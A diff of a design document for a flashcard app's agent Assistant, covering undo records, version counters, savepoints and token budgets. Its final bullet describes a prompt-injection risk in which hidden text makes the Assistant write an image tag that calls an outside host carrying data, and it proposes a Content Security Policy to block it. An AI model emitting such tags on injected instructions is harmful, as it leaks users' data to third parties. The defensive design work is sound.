@@ -17,4 +17,13 @@ The **User** wants the **Assistant** to work like an agent: "organize my Japanes
 - New table `assistant_changes` (one row per change, with a `before` snapshot) and write tools that take lists, so a reorganization fits within the step limit (raised from 8 to 20).
 - The Suggestion board design needs a redesign: a done list plus **Undo**, with accept/reject only on delete **Suggestions**.
 - Every write tool must call the same server functions as hand edits, so HTML cleaning and **User** checks cannot be skipped.
-- **Undo** spots hand edits by `updated_at`, so every edit, move and rename (by hand or by the **Assistant**) must set it. `tags` has no `updated_at` yet; it gets one in milestone 2.
+- **Undo** spots hand edits by a version number on each **Note**, **Deck** and **Tag** (see "Version, not `updated_at`" below), so every edit, move and rename, by hand or by the **Assistant**, must bump it.
+
+## To settle when building milestone 2 (review of 2026-10-02)
+
+- **Card deletions stay Suggestions.** Unticking Production in `updateNote` deletes that Card and its Review Log. The Assistant's `edit_notes` and **Undo** must not be able to do that silently: give `updateNote` an explicit flag only hand edits can set, and have **Undo** apply its "reviewed since" check to any Card it would remove.
+- **Undoing `create_deck`** deletes the Deck only when it has no **Notes** and no **Subdecks** (Notes and Subdecks cascade on delete); otherwise it is skipped and named.
+- **One item at a time.** Each **Undo** item runs in its own savepoint and is skipped with a reason on conflict (for example a Deck or Tag renamed back onto a name the **User** has taken since). A `rename_tag` onto an existing Tag is a merge, so its `before` records the Note IDs. Mark the reply undone with `UPDATE … SET undone_at = now() WHERE undone_at IS NULL RETURNING`, so a double click can't undo twice.
+- **Version, not `updated_at`.** Postgres keeps microseconds and JavaScript milliseconds, so comparing timestamps is fragile. Use an integer `version` on `notes`, `decks` and `tags`, bumped by every write (tagging bumps the Note, moving bumps the Deck).
+- **Field patches.** `edit_notes` takes only the fields that change and the server merges them, which is also far cheaper in output tokens. Set `max_tokens` per step and a token budget per request; the 20-step cap alone doesn't limit spend.
+- **Images from outside.** A hidden instruction could make the Assistant write `<img src="https://elsewhere/?data">`. Before the Assistant ships, add a Content Security Policy `img-src 'self'` plus the Supabase Storage host, or accept only Media paths in content from the Assistant or a Share Link.
